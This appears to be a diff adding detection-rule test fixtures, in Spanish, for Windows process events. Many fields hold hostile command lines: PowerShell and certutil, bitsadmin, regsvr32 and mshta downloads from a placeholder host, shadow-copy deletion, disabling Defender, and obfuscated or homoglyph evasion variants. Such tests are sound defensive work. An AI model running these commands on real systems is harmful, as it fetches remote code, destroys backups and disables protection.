@@ -1,0 +1,179 @@
+# Casos de las reglas (la condición, sin correlación). "expect" es lo esperado.
+TG-PRC-001:
+  - {name: word lanza cmd, expect: true, fields: {ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', Image: 'C:\Windows\System32\cmd.exe'}}
+  - {name: excel con prefijo extendido, expect: true, fields: {ParentImage: '\\?\C:\Program Files\Office\EXCEL.EXE', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'}}
+  - {name: hijo renombrado detectado por OriginalFileName, expect: true, fields: {ParentImage: 'C:\Office\WINWORD.EXE', Image: 'C:\Users\x\q.exe', OriginalFileName: 'Cmd.Exe'}}
+  - {name: explorer lanza cmd, expect: false, fields: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\cmd.exe'}}
+  - {name: word lanza el bloc de notas, expect: false, fields: {ParentImage: 'C:\Office\WINWORD.EXE', Image: 'C:\Windows\notepad.exe', OriginalFileName: 'NOTEPAD.EXE'}}
+TG-PRC-002:
+  - {name: wscript con script en Temp, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\x\AppData\Local\Temp\a.vbs'}}
+  - {name: mayusculas en la ruta, expect: true, fields: {Image: 'C:\Windows\System32\WScript.exe', CommandLine: 'WSCRIPT C:\USERS\X\DOWNLOADS\A.JS'}}
+  - {name: separadores con barra normal, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:/Users/x/AppData/Local/Temp/a.vbs'}}
+  - {name: nombre corto 8.3 de AppData, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\x\APPDAT~1\a.vbs'}}
+  - {name: nombre corto 8.3 de Downloads, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\x\DOWNLO~1\a.vbs'}}
+  - {name: ProgramData, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\ProgramData\x\a.vbs'}}
+  - {name: Users Public, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\Public\a.vbs'}}
+  - {name: ruta con comillas intercaladas, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\x\AppData\Local\Te""mp\a.vbs'}}
+  - {name: caret en el comando, expect: true, fields: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript.exe C:\Users\x\Down^loads\a.js'}}
+  - {name: script en recurso de red UNC, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript \\srv\share\a.js'}}
+  - {name: UNC entre comillas, expect: true, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript "\\srv\share\a.js"'}}
+  - {name: directorio de trabajo en Downloads, expect: true, fields: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta a.hta', CurrentDirectory: 'C:\Users\x\Downloads\'}}
+  - {name: directorio de trabajo sin barra final, expect: true, fields: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta a.hta', CurrentDirectory: 'C:\Users\x\AppData\Local\Temp'}}
+  - {name: binario renombrado por OriginalFileName, expect: true, fields: {Image: 'C:\Users\x\q.exe', OriginalFileName: 'wscript.exe', CommandLine: 'q.exe C:\Users\x\AppData\Local\Temp\a.vbs'}}
+  - {name: wscript con script en carpeta de administracion, expect: false, fields: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\scripts\a.vbs', CurrentDirectory: 'C:\scripts\'}}
+  - {name: bloc de notas con archivo en Temp, expect: false, fields: {Image: 'C:\Windows\notepad.exe', OriginalFileName: 'NOTEPAD.EXE', CommandLine: 'notepad C:\Users\x\AppData\Local\Temp\a.txt'}}
+  - {name: directorio de trabajo de sistema, expect: false, fields: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta a.hta', CurrentDirectory: 'C:\Windows\System32\'}}
+TG-PRC-003:
+  - {name: enc clasico, expect: true, fields: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=='}}
+  - {name: guion Unicode U+2010, expect: true, fields: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: "powershell.exe \u2010enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=="}}
+  - {name: guion largo U+2014, expect: true, fields: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: "powershell.exe \u2014EncodedCommand JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=="}}
+  - {name: barra y mayusculas, expect: true, fields: {Image: 'C:\Windows\System32\POWERSHELL.EXE', CommandLine: 'POWERSHELL /EC JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=='}}
+  - {name: espacio de ancho cero en el comando, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -en\u200bc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=="}}
+  - {name: marca combinante dentro de la opcion, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -en\u0301c JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=="}}
+  - {name: carga entre comillas dobles, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell.exe -enc "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA"'}}
+  - {name: opcion partida con comillas, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell.exe -e"nc" SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA'}}
+  - {name: caret en el nombre del programa, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'p^owershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA'}}
+  - {name: espacios repetidos y oculto con bypass, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell -w  hidden -ep  bypass -c calc'}}
+  - {name: oculto con nop, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell -w hidden -nop -c calc'}}
+  - {name: descarga con IEX, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://x/a')\""}}
+  - {name: iex al final de la cadena tras tuberia, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c (New-Object Net.WebClient).DownloadString('http://x/a')|iex"}}
+  - {name: iex entre llaves y bloque de script, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"&{iex((New-Object Net.WebClient).DownloadString('http://x/a'))}\""}}
+  - {name: iex al final dentro de llaves, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"&{(New-Object Net.WebClient).DownloadString('http://x/a')|iex}\""}}
+  - {name: iex tras una barra invertida, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"(iwr http://x/a)\\iex\""}}
+  - {name: iex seguido de punto y coma, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"(iwr http://x/a).Content|iex;\""}}
+  - {name: iex con acentos graves, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: "powershell -c \"I`EX (New-Object Net.WebClient).Down`loadString('http://x/a')\""}}
+  - {name: binario renombrado detectado por OriginalFileName, expect: true, fields: {Image: 'C:\Temp\x.exe', OriginalFileName: 'PowerShell.EXE', CommandLine: 'x.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=='}}
+  - {name: script normal, expect: false, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell -File C:\scripts\backup.ps1'}}
+  - {name: evasion documentada - solo oculto, expect: false, note: sin opciones de evasion no se alerta, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell -w hidden -c calc'}}
+  - {name: cmd con texto -enc, expect: false, fields: {Image: 'C:\Windows\System32\cmd.exe', OriginalFileName: 'Cmd.Exe', CommandLine: 'cmd /c echo -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdA=='}}
+  - {name: palabra que contiene iex, expect: false, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell -c "Write-Host iexample; DownloadString"'}}
+TG-PRC-004:
+  - {name: certutil urlcache, expect: true, fields: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil.exe -urlcache -f http://x/a.exe a.exe'}}
+  - {name: certutil con barra y mayusculas, expect: true, fields: {Image: 'C:\Windows\System32\CertUtil.exe', CommandLine: 'CERTUTIL /URLCACHE /F http://x/a'}}
+  - {name: certutil con caret, expect: true, fields: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlc^ache -f http://x/a a'}}
+  - {name: ruta con i sin punto U+0131 es el mismo archivo en NTFS, expect: true, fields: {Image: "C:\\Windows\\System32\\certut\u0131l.exe", CommandLine: 'certutil -urlcache -f http://x/a a'}}
+  - {name: ruta con ancho completo no se pliega, expect: false, note: solo U+0131 y U+017F se pliegan en rutas; lo señala TG-PRC-012, fields: {Image: "C:\\Windows\\System32\\certutil\uff0eexe", CommandLine: 'certutil -urlcache -f http://x/a a'}}
+  - {name: linea de comandos con i sin punto U+0131, expect: true, fields: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: "certut\u0131l -urlcache -f http://x/a a"}}
+  - {name: certutil renombrado, expect: true, fields: {Image: 'C:\Temp\q.exe', OriginalFileName: 'CertUtil.exe', CommandLine: 'q.exe -decode a.b64 a.exe'}}
+  - {name: bitsadmin transfer, expect: true, fields: {Image: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /transfer j http://x/a C:\a.exe'}}
+  - {name: mshta con URL, expect: true, fields: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta http://x/a.hta'}}
+  - {name: mshta renombrado, expect: true, fields: {Image: 'C:\Temp\x.exe', OriginalFileName: 'MSHTA.EXE', CommandLine: 'x.exe http://x/a.hta'}}
+  - {name: regsvr32 scrobj, expect: true, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll'}}
+  - {name: regsvr32 con https, expect: true, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /i:https://x/a.sct x.dll'}}
+  - {name: regsvr32 con ftp, expect: true, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /i:ftp://x/a.sct x.dll'}}
+  - {name: regsvr32 con UNC, expect: true, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /i:"\\srv\s\a.sct" x.dll'}}
+  - {name: regsvr32 renombrado, expect: true, fields: {Image: 'C:\Temp\r.exe', OriginalFileName: 'REGSVR32.EXE', CommandLine: 'r.exe /s /i:http://x/a.sct x.dll'}}
+  - {name: rundll32 javascript, expect: true, fields: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication"'}}
+  - {name: rundll32 renombrado, expect: true, fields: {Image: 'C:\Temp\d.exe', OriginalFileName: 'RUNDLL32.EXE', CommandLine: 'd.exe javascript:alert(1)'}}
+  - {name: certutil hashfile, expect: false, fields: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile a.exe SHA256'}}
+  - {name: mshta con archivo local, expect: false, fields: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta C:\app\help.hta'}}
+  - {name: regsvr32 de una dll, expect: false, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s foo.dll'}}
+  - {name: regsvr32 con archivo local, expect: false, fields: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /i:C:\x\a.ini foo.dll'}}
+TG-PRC-005:
+  - {name: vssadmin delete shadows, expect: true, fields: {Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin.exe delete shadows /all /quiet'}}
+  - {name: mayusculas, expect: true, fields: {Image: 'C:\Windows\System32\VSSADMIN.EXE', CommandLine: 'VSSADMIN Delete Shadows /All'}}
+  - {name: palabra entre comillas, expect: true, fields: {Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin "delete" shadows /all'}}
+  - {name: ancho completo en el nombre, expect: true, fields: {Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: "\uff56\uff53\uff53admin delete shadows /all"}}
+  - {name: s larga U+017F, expect: true, fields: {Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: "vssadmin delete \u017fhadows /all"}}
+  - {name: wmic shadowcopy, expect: true, fields: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic shadowcopy delete'}}
+  - {name: bcdedit recoveryenabled no, expect: true, fields: {Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /set {default} recoveryenabled No'}}
+  - {name: bcdedit con comillas, expect: true, fields: {Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /set {default} "recoveryenabled" "no"'}}
+  - {name: wbadmin delete catalog, expect: true, fields: {Image: 'C:\Windows\System32\wbadmin.exe', CommandLine: 'wbadmin delete catalog -quiet'}}
+  - {name: CIM Remove-CimInstance, expect: true, fields: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Get-CimInstance Win32_ShadowCopy | Remove-CimInstance'}}
+  - {name: Delete() de WMI, expect: true, fields: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell (Get-WmiObject Win32_ShadowCopy).Delete()'}}
+  - {name: wrapper cmd, expect: true, fields: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c vssadmin delete shadows /all /quiet'}}
+  - {name: binario renombrado por OriginalFileName, expect: true, fields: {Image: 'C:\Temp\v.exe', OriginalFileName: 'VSSADMIN.EXE', CommandLine: 'v.exe delete shadows /all'}}
+  - {name: vssadmin list, expect: false, fields: {Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin list shadows'}}
+  - {name: bcdedit enum, expect: false, fields: {Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /enum'}}
+  - {name: un editor abre un archivo con ese nombre, expect: false, fields: {Image: 'C:\Windows\notepad.exe', OriginalFileName: 'NOTEPAD.EXE', CommandLine: 'notepad.exe C:\notes\vssadmin delete shadows.txt'}}
+TG-PRC-007:
+  - {name: svchost en Temp, expect: true, fields: {Image: 'C:\Users\x\AppData\Local\Temp\svchost.exe'}}
+  - {name: lsass con prefijo extendido, expect: true, fields: {Image: '\\?\C:\Temp\lsass.exe'}}
+  - {name: directorio falso System32 bajo Users, expect: true, fields: {Image: 'C:\Users\x\Windows\System32\svchost.exe'}}
+  - {name: subcarpeta de System32, expect: true, fields: {Image: 'C:\Windows\System32\spool\drivers\color\svchost.exe'}}
+  - {name: raiz Windows en otra unidad, expect: true, fields: {Image: 'E:\Windows\System32\svchost.exe'}}
+  - {name: directorio con espacio de ancho cero, expect: true, fields: {Image: "C:\\Windows\\System32\u200b\\svchost.exe"}}
+  - {name: directorio con marca combinante, expect: true, fields: {Image: "C:\\Windows\\Syste\u0301m32\\svchost.exe"}}
+  - {name: directorio con ancho completo, expect: true, fields: {Image: "C:\\Windows\\\uff33ystem32\\svchost.exe"}}
+  - {name: WinSxS demasiado profundo, expect: true, fields: {Image: 'C:\Windows\WinSxS\a\b\svchost.exe'}}
+  - {name: svchost legitimo, expect: false, fields: {Image: 'C:\Windows\System32\svchost.exe'}}
+  - {name: explorer legitimo, expect: false, fields: {Image: 'C:\Windows\explorer.exe'}}
+  - {name: SysWOW64 con prefijo y mayusculas, expect: false, fields: {Image: '\\?\C:\WINDOWS\SysWOW64\dllhost.exe'}}
+  - {name: barras normales, expect: false, fields: {Image: 'C:/Windows/System32/svchost.exe'}}
+  - {name: copia legitima en WinSxS, expect: false, fields: {Image: 'C:\Windows\WinSxS\amd64_microsoft-windows-x\dllhost.exe'}}
+TG-PRC-008:
+  - {name: wmiprvse lanza powershell, expect: true, fields: {ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'}}
+  - {name: mshta lanza cmd, expect: true, fields: {ParentImage: 'C:\Windows\System32\mshta.exe', Image: 'C:\Windows\System32\cmd.exe'}}
+  - {name: wmiprvse lanza rundll32, expect: true, fields: {ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', Image: 'C:\Windows\System32\rundll32.exe'}}
+  - {name: hijo renombrado por OriginalFileName, expect: true, fields: {ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', Image: 'C:\Temp\x.exe', OriginalFileName: 'PowerShell.EXE'}}
+  - {name: wmiprvse lanza otro programa, expect: false, fields: {ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', Image: 'C:\Windows\System32\wbem\WmiApSrv.exe', OriginalFileName: 'WmiApSrv.exe'}}
+  - {name: explorer lanza cmd, expect: false, fields: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\cmd.exe'}}
+TG-PRC-009:
+  - {name: whoami, expect: true, fields: {Image: 'C:\Windows\System32\whoami.exe', User: 'PC\x'}}
+  - {name: net1 user, expect: true, fields: {Image: 'C:\Windows\System32\net1.exe', CommandLine: 'C:\Windows\system32\net1 user', User: 'PC\x'}}
+  - {name: ipconfig all con barra, expect: true, fields: {Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: 'ipconfig /ALL', User: 'PC\x'}}
+  - {name: ipconfig sin argumentos, expect: false, fields: {Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: 'ipconfig', User: 'PC\x'}}
+  - {name: net stop, expect: false, fields: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net.exe stop spooler', User: 'PC\x'}}
+  - {name: net use con /user no cuenta, expect: false, fields: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net use z: \\x /user:bob', User: 'PC\x'}}
+  - {name: net user con espacios repetidos, expect: true, fields: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net   user   bob', User: 'PC\x'}}
+TG-PRC-010:
+  - {name: Set-MpPreference desactiva, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -DisableRealtimeMonitoring $true'}}
+  - {name: sintaxis con dos puntos, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -DisableRealtimeMonitoring:$true'}}
+  - {name: alias drtm, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -drtm 1'}}
+  - {name: alias dbm, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -dbm $true'}}
+  - {name: alias dioavp, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -dioavp:$true'}}
+  - {name: alias dscrptsc, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -dscrptsc $true'}}
+  - {name: alias dbaf, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -dbaf $true'}}
+  - {name: exclusion con Add, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Add-MpPreference -ExclusionPath C:\x'}}
+  - {name: exclusion con Set, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -ExclusionExtension .exe'}}
+  - {name: comandos con comillas y espacios, expect: true, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell  "Set-MpPreference"  -DisableRealtimeMonitoring  $true'}}
+  - {name: sc stop windefend, expect: true, fields: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc stop WinDefend'}}
+  - {name: reg add DisableAntiSpyware, expect: true, fields: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add HKLM\SOFTWARE\Policies\Microsoft\Windows Defender /v DisableAntiSpyware /d 1'}}
+  - {name: Get-MpPreference, expect: false, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Get-MpPreference'}}
+  - {name: reactivar la proteccion, expect: false, fields: {Image: 'C:\Windows\System32\powershell.exe', CommandLine: 'powershell Set-MpPreference -DisableRealtimeMonitoring $false'}}
+  - {name: sc query, expect: false, fields: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc query windefend'}}
+TG-PRC-011:
+  - {name: schtasks create de usuario, expect: true, fields: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn x /tr c:\a.exe', IntegrityLevel: 'Medium'}}
+  - {name: schtasks create con guion, expect: true, fields: {Image: 'C:\Windows\System32\SCHTASKS.exe', CommandLine: 'schtasks -Create /tn x', IntegrityLevel: 'High'}}
+  - {name: sc create, expect: true, fields: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc create evil binPath= c:\a.exe', IntegrityLevel: 'High'}}
+  - {name: schtasks query, expect: false, fields: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /query', IntegrityLevel: 'Medium'}}
+  - {name: create como SYSTEM, expect: false, fields: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn x', IntegrityLevel: 'System'}}
+TG-PRC-012:
+  - {name: o cirilica en svchost, expect: true, fields: {Image: "C:\\Users\\x\\svch\u043est.exe"}}
+  - {name: caracteres CJK, expect: true, fields: {Image: "C:\\Users\\x\\\u6f22\u5b57.exe"}}
+  - {name: nombre ASCII, expect: false, fields: {Image: 'C:\Windows\System32\svchost.exe'}}
+  - {name: Configuracion con acento, expect: false, fields: {Image: "C:\\Program Files\\App\\Configuraci\u00f3n.exe"}}
+  - {name: Munoz con enie, expect: false, fields: {Image: "C:\\Users\\x\\Mu\u00f1oz.exe"}}
+  - {name: letras latinas acentuadas extendidas, expect: false, fields: {Image: "C:\\Users\\x\\\u0141\u00f3d\u017a\u0161.exe"}}
+  - {name: o cirilica con directorio acentuado, expect: true, fields: {Image: "C:\\Users\\Jos\u00e9\\svch\u043est.exe"}}
+  - {name: letra griega, expect: true, fields: {Image: "C:\\Users\\x\\\u03b1pp.exe"}}
+  - {name: a con marca combinante en vez de precompuesta, expect: true, fields: {Image: "C:\\Users\\x\\Configuracio\u0301n.exe"}}
+  - {name: signo Kelvin en taskhostw, expect: true, fields: {Image: "C:\\Windows\\System32\\tas\u212ahostw.exe"}}
+  - {name: signo de Latin-1 fuera de las letras, expect: true, fields: {Image: "C:\\Users\\x\\app\u00aa.exe"}}
+  - {name: csrss con marca combinante, expect: true, fields: {Image: "C:\\Windows\\System32\\csrs\u0301s.exe"}}
+  - {name: csrss con letras de ancho completo, expect: true, fields: {Image: "C:\\Windows\\System32\\\uff43\uff53\uff52\uff53\uff53.exe"}}
+  - {name: csrss con espacio de ancho cero, expect: true, fields: {Image: "C:\\Windows\\System32\\csr\u200bss.exe"}}
+  - {name: acento latino solo en un directorio, expect: false, fields: {Image: "C:\\Users\\Jos\u00e9\\a.exe"}}
+  - {name: no ASCII solo en un directorio, expect: false, fields: {Image: "C:\\Users\\\u6f22\u5b57\\a.exe"}}
+  - {name: barra dental U+01C0 imitando l en lsass, expect: true, fields: {Image: "C:\\Users\\x\\\u01c0sass.exe"}}
+  - {name: iota latina U+0196, expect: true, fields: {Image: "C:\\Users\\x\\\u0196explore.exe"}}
+  - {name: j sin punto U+0237, expect: true, fields: {Image: "C:\\Users\\x\\\u0237ava.exe"}}
+  - {name: signo de multiplicacion, expect: true, fields: {Image: "C:\\Users\\x\\a\u00d7b.exe"}}
+  - {name: kra U+0138, expect: true, fields: {Image: "C:\\Users\\x\\tas\u0138host.exe"}}
+TG-PRC-013:
+  - {name: svchost con o acentuada, expect: true, fields: {Image: "C:\\Users\\x\\svch\u00f3st.exe"}}
+  - {name: lsass con a grave, expect: true, fields: {Image: "C:\\Temp\\ls\u00e0ss.exe"}}
+  - {name: explorer con marca combinante, expect: true, fields: {Image: "C:\\x\\expl\u006f\u0301rer.exe"}}
+  - {name: mayusculas y acento, expect: true, fields: {Image: "C:\\TEMP\\SVCH\u00d3ST.EXE"}}
+  - {name: prefijo extendido, expect: true, fields: {Image: "\\\\?\\C:\\x\\r\u00fandll32.exe"}}
+  - {name: dwm con marca combinante, expect: true, fields: {Image: "C:\\x\\dwm\u0301.exe"}}
+  - {name: runtimebroker con acentos, expect: true, fields: {Image: "C:\\x\\r\u00fantimebr\u00f3ker.exe"}}
+  - {name: lsass con l con trazo, expect: true, fields: {Image: "C:\\Users\\x\\\u0142sass.exe"}}
+  - {name: svchost con o barrada, expect: true, fields: {Image: "C:\\Users\\x\\svch\u00f8st.exe"}}
+  - {name: dllhost con o barrada mayuscula, expect: true, fields: {Image: "C:\\Temp\\DLLH\u00d8ST.EXE"}}
+  - {name: dllhost con l con punto medio, expect: true, fields: {Image: "C:\\Users\\x\\d\u0140lhost.exe"}}
+  - {name: svchost legitimo, expect: false, fields: {Image: 'C:\Windows\System32\svchost.exe'}}
+  - {name: svchost en otra carpeta sin acentos va a TG-PRC-007, expect: false, fields: {Image: 'C:\Users\x\svchost.exe'}}
+  - {name: Configuracion no es un binario de Windows, expect: false, fields: {Image: "C:\\x\\Configuraci\u00f3n.exe"}}
+  - {name: nombre con acento solo en el directorio, expect: false, fields: {Image: "C:\\Users\\Jos\u00e9\\svchost.exe"}}
+  - {name: otro nombre acentuado, expect: false, fields: {Image: "C:\\x\\Mu\u00f1oz.exe"}}
